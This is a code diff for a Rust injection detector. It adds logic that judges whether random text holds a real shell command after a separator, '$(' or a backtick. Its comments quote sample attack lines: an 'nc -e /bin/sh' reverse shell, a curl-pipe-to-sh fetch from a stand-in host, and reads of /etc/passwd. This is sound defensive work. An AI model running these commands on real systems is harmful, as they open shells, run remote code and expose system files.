@@ -30,7 +30,18 @@ mod tests;
 mod windows;
 mod words;
 
-use words::{DANGEROUS, DANGEROUS_WINDOWS, EXTRA, WINDOWS, WINDOWS_LONG};
+use chars::file_chars;
+use command::Command;
+use words::{
+    DANGEROUS, DANGEROUS_WINDOWS, DOWNLOADERS, EXTRA, PROBES, READERS, WINDOWS, WINDOWS_LONG,
+};
+
+/// Kinds of symbol a command line in random text holds at most: `nc -e /bin/sh
+/// 10.0.0.1 4444` holds three (`-`, `/`, `.`), `$(curl -s http://x/a.sh|sh)` five; thirty
+/// characters of random text about ten.
+const LINE_SYMBOLS: usize = 5;
+/// Longest command line read after a separator, `$(` or a backtick in random text.
+const LINE_LEN: usize = 256;
 
 pub(crate) struct Shell {
     commands: HashSet<String>,
@@ -110,4 +121,78 @@ impl Shell {
                 .unwrap(),
         }
     }
+
+    /// Whether the command `c`, found in random text (`crate::noise`), is one an injection
+    /// runs. Random text spells names of one to three letters between separators by
+    /// chance (`(ss)`, `;w>j|`, `&ar;`, `(dd)`, `` `rm ?l2…` ``). There a command counts
+    /// when its arguments name a system directory (`/etc/passwd`) or wildcards hide it;
+    /// otherwise a name that short counts only if it is a probe (`id`, `ls`, `pwd`: what
+    /// shows something on its own) or, with arguments or as the whole of a substitution
+    /// (`whole`: `$(sh)` runs what the program reads), a dangerous command (`sh`, `nc`,
+    /// `rm`), a downloader, a Windows tool or a reader (`cat`, `od`, `ps`). Alone in a
+    /// segment, those run nothing an attacker sees (`;su;`, `|nc)`).
+    fn runs_in_noise(&self, c: &Command, whole: bool) -> bool {
+        let n = c.name.as_str();
+        c.system_path
+            || c.globbed
+            || c.glob_file
+            || n.len() >= 4
+            || PROBES.contains(&n)
+            || ((!c.bare || whole)
+                && (self.dangerous.contains(n)
+                    || [DOWNLOADERS, WINDOWS, READERS]
+                        .iter()
+                        .any(|l| l.contains(&n))))
+    }
+
+    /// Whether random text `v` holds a command line where a separator, `$(` or a backtick
+    /// opens one (`;cat /etc/passwd`, `$(id)`, `` x`id` ``): a command that counts there
+    /// ([`Self::runs_in_noise`]), the line up to what ends it being a [`command_line`].
+    /// Noise after a separator or between backticks reads as a command by chance
+    /// (`` `rm ?l2b)-i%w$_aoo:` ``), not as a command line.
+    pub(crate) fn command_line_in_noise(&self, v: &str) -> bool {
+        let b = v.as_bytes();
+        (0..b.len()).any(|i| {
+            let (ends, substitution): (&[char], _) = match b[i] {
+                b'`' => (&['`'], true),
+                b'(' if i > 0 && b[i - 1] == b'$' => (&[')'], true),
+                b';' | b'&' | b'|' | b'\n' => (&[';', '&', '|', '\n', '`', ')'], false),
+                _ => return false,
+            };
+            let rest = &v[i + 1..];
+            let end = rest.find(ends);
+            let line = &rest[..end.unwrap_or(rest.len())];
+            let whole = substitution && end.is_some();
+            // (a command line holds no `<` or `>`: no redirections to read)
+            line.len() <= LINE_LEN
+                && command_line(line)
+                && (self.command(line, false)).is_some_and(|c| self.runs_in_noise(&c, whole))
+        })
+    }
+}
+
+/// Whether `line` reads as a command line rather than noise: words made of what file
+/// names, flags, paths and URLs are made of ([`file_chars`]) between white space and
+/// separators, with at most [`LINE_SYMBOLS`] kinds of symbol (`sh -c id`,
+/// `cat /etc/passwd|base64`; not `rm ?l2b)-i%w$_aoo:` or `nc -g]j{`).
+fn command_line(line: &str) -> bool {
+    few_symbols(line)
+        && line
+            .split(|c: char| c.is_whitespace() || "|;&".contains(c))
+            .filter(|w| !w.is_empty())
+            .all(file_chars)
+}
+
+/// Whether `s` holds at most [`LINE_SYMBOLS`] kinds of symbol.
+fn few_symbols(s: &str) -> bool {
+    let mut seen = Vec::with_capacity(LINE_SYMBOLS + 1);
+    for c in s.chars().filter(|&c| crate::noise::symbol(c)) {
+        if !seen.contains(&c) {
+            seen.push(c);
+            if seen.len() > LINE_SYMBOLS {
+                return false;
+            }
+        }
+    }
+    true
 }
